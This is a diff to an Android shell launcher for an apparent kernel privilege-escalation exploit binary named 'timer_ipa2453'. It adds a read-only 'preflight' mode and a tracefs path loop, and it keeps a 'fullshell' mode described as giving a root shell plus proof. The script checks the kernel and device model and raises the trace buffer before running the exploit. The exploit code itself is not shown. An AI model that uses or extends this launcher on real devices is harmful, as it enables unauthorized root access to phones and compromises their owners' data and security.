@@ -10,9 +10,19 @@ echo "[*] kernel: $(uname -r)"
 echo "[*] model : $(getprop ro.product.model)"
 [ -x "$BIN" ] || { echo "[x] missing $BIN"; exit 1; }
 
-echo 16384 > /sys/kernel/tracing/buffer_size_kb 2>/dev/null && echo "[*] tracefs ring raised"
+for TR in /sys/kernel/tracing /sys/kernel/debug/tracing; do
+  [ -d "$TR" ] || continue
+  echo 16384 > "$TR/buffer_size_kb" 2>/dev/null && echo "[*] tracefs ring raised ($TR)"
+  break
+done
 
 case "$MODE" in
+  preflight)
+    echo "[*] running preflight (read only, no exploit code)"
+    cd "$D" || exit 1
+    ./timer_ipa2453 preflight 2>&1 | tee /data/local/tmp/preflight.log
+    echo "[*] log: /data/local/tmp/preflight.log"
+    ;;
   fullshell)
     echo "[*] running fullshell (root shell + proof)"
     cd "$D" || exit 1
@@ -24,6 +34,6 @@ case "$MODE" in
     exec ./timer_ipa2453 fake
     ;;
   *)
-    echo "usage: $0 [fullshell|fake]"; exit 1
+    echo "usage: $0 [preflight|fullshell|fake]"; exit 1
     ;;
 esac
